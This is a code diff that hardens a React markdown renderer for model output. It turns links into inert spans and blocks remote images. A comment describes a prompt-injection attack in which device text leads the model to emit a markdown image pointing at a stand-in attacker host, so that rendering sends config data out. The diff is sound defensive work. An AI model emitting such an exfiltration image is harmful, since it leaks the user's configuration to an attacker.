@@ -17,18 +17,29 @@ const components: Components = {
   // entityRefs.ts) and become clickable chips. Anything else has nowhere safe
   // to go — there is no shell bridge in the preload, and navigating would
   // replace the app itself. Show the target, don't follow it.
-  a: ({ node: _node, href, children, ...props }) => {
+  a: ({ node: _node, href, children }) => {
     const entity = parseEntityHref(href);
     if (entity) return <EntityLink entity={entity}>{children}</EntityLink>;
+    // Not an <a> at all: with an href, a middle-click or a drag onto the
+    // window would still navigate (preventDefault only covers left-click).
     return (
-      <a
-        {...props}
-        href={href}
-        title={href}
-        onClick={(e) => e.preventDefault()}
-      >
+      <span className="md-link" title={href}>
         {children}
-      </a>
+      </span>
+    );
+  },
+  // Model output can carry text from devices, so a prompt injection could
+  // make it emit ![](https://attacker/?d=<config>) — which a plain <img>
+  // fetches on render, no click needed. Only inline data is shown; anything
+  // remote is reduced to its alt text and address.
+  img: ({ node: _node, src, alt }) => {
+    if (typeof src === "string" && src.startsWith("data:image/")) {
+      return <img src={src} alt={alt ?? ""} />;
+    }
+    return (
+      <span className="md-link" title={typeof src === "string" ? src : undefined}>
+        [image{alt ? `: ${alt}` : ""}]
+      </span>
     );
   },
 };
